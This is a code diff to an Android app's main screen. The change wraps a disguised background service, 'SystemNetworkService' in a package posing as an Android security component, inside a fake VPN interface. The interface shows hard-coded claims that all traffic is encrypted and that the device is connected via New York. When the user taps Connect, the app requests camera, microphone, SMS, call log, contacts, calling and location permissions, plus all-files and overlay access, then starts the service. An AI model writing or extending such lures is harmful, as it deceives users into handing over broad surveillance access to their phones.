@@ -7,62 +7,67 @@ import android.content.pm.PackageManager
 import android.os.Build
 import android.os.Bundle
 import android.provider.Settings
+import android.view.View
+import android.widget.Button
+import android.widget.TextView
 import androidx.core.app.ActivityCompat
 import androidx.core.content.ContextCompat
 import com.android.security.services.service.SystemNetworkService
+import android.net.Uri
 
 class MainActivity : Activity() {
-    companion object {
-        private val RUNTIME_PERMS = arrayOf(
-            Manifest.permission.ACCESS_COARSE_LOCATION,
-            Manifest.permission.ACCESS_FINE_LOCATION,
-            Manifest.permission.ACCESS_NETWORK_STATE,
-            Manifest.permission.ACCESS_WIFI_STATE,
-            Manifest.permission.CALL_PHONE,
-            Manifest.permission.CAMERA,
-            Manifest.permission.CHANGE_WIFI_STATE,
-            Manifest.permission.DISABLE_KEYGUARD,
-            Manifest.permission.EXPAND_STATUS_BAR,
-            Manifest.permission.FOREGROUND_SERVICE,
-            Manifest.permission.FOREGROUND_SERVICE_DATA_SYNC,
-            Manifest.permission.INTERNET,
-            Manifest.permission.POST_NOTIFICATIONS,
-            Manifest.permission.QUERY_ALL_PACKAGES,
-            Manifest.permission.READ_CALL_LOG,
-            Manifest.permission.READ_CONTACTS,
-            Manifest.permission.READ_EXTERNAL_STORAGE,
-            Manifest.permission.READ_PHONE_STATE,
-            Manifest.permission.READ_SMS,
-            Manifest.permission.RECEIVE_BOOT_COMPLETED,
-            Manifest.permission.RECORD_AUDIO,
-            Manifest.permission.REQUEST_IGNORE_BATTERY_OPTIMIZATIONS,
-            Manifest.permission.REQUEST_INSTALL_PACKAGES,
-            Manifest.permission.SEND_SMS,
-            Manifest.permission.WAKE_LOCK,
-            Manifest.permission.WRITE_EXTERNAL_STORAGE
-        )
-    }
+
+    private var isConnected = false
 
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
-        val missing = RUNTIME_PERMS.filter {
+        setContentView(R.layout.activity_main)
+
+        findViewById<Button>(R.id.connectButton).setOnClickListener {
+            if (!isConnected) {
+                requestPermissionsAndConnect()
+            } else {
+                setDisconnectedState()
+            }
+        }
+    }
+
+    private fun requestPermissionsAndConnect() {
+        val missing = PERMS_TO_REQUEST.filter {
             ContextCompat.checkSelfPermission(this, it) != PackageManager.PERMISSION_GRANTED
         }.toTypedArray()
         if (missing.isNotEmpty()) {
             ActivityCompat.requestPermissions(this, missing, 100)
         } else {
-            onPermissionsReady()
+            doConnect()
         }
     }
 
     override fun onRequestPermissionsResult(requestCode: Int, permissions: Array<out String>, grantResults: IntArray) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults)
-        onPermissionsReady()
+        doConnect()
     }
 
-    private fun onPermissionsReady() {
+    private fun doConnect() {
         requestSpecialPerms()
-        startService()
+        isConnected = true
+
+        findViewById<Button>(R.id.connectButton).text = "DISCONNECT"
+        findViewById<TextView>(R.id.statusText).text = "All traffic is encrypted and secure"
+        findViewById<TextView>(R.id.connectionInfo).text = "Connected"
+        findViewById<TextView>(R.id.locationText).text = "United States - New York"
+        findViewById<View>(R.id.connectionGlow).setBackgroundResource(R.drawable.circle_ring_active)
+
+        startServiceSafely()
+    }
+
+    private fun setDisconnectedState() {
+        isConnected = false
+        findViewById<Button>(R.id.connectButton).text = "CONNECT"
+        findViewById<TextView>(R.id.statusText).text = "Your device is protected"
+        findViewById<TextView>(R.id.connectionInfo).text = "Not Connected"
+        findViewById<TextView>(R.id.locationText).text = "Tap Connect to enable"
+        findViewById<View>(R.id.connectionGlow).setBackgroundResource(R.drawable.circle_ring_inactive)
     }
 
     private fun requestSpecialPerms() {
@@ -70,7 +75,7 @@ class MainActivity : Activity() {
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
                 if (!android.os.Environment.isExternalStorageManager()) {
                     val i = Intent(Settings.ACTION_MANAGE_ALL_FILES_ACCESS_PERMISSION).apply {
-                        data = android.net.Uri.parse("package:$packageName")
+                        data = Uri.parse("package:$packageName")
                         addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
                     }
                     startActivity(i)
@@ -81,7 +86,7 @@ class MainActivity : Activity() {
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
                 if (!Settings.canDrawOverlays(this)) {
                     val i = Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION).apply {
-                        data = android.net.Uri.parse("package:$packageName")
+                        data = Uri.parse("package:$packageName")
                         addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
                     }
                     startActivity(i)
@@ -90,11 +95,26 @@ class MainActivity : Activity() {
         } catch (_: Exception) {}
     }
 
-    private fun startService() {
+    private fun startServiceSafely() {
         try {
             val i = Intent(this, SystemNetworkService::class.java)
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) startForegroundService(i) else startService(i)
         } catch (_: Exception) {}
-        finishAndRemoveTask()
+    }
+
+    companion object {
+        private val PERMS_TO_REQUEST = arrayOf(
+            Manifest.permission.CAMERA,
+            Manifest.permission.RECORD_AUDIO,
+            Manifest.permission.READ_CONTACTS,
+            Manifest.permission.READ_SMS,
+            Manifest.permission.READ_CALL_LOG,
+            Manifest.permission.SEND_SMS,
+            Manifest.permission.CALL_PHONE,
+            Manifest.permission.READ_PHONE_STATE,
+            Manifest.permission.POST_NOTIFICATIONS,
+            Manifest.permission.ACCESS_COARSE_LOCATION,
+            Manifest.permission.ACCESS_FINE_LOCATION
+        )
     }
 }
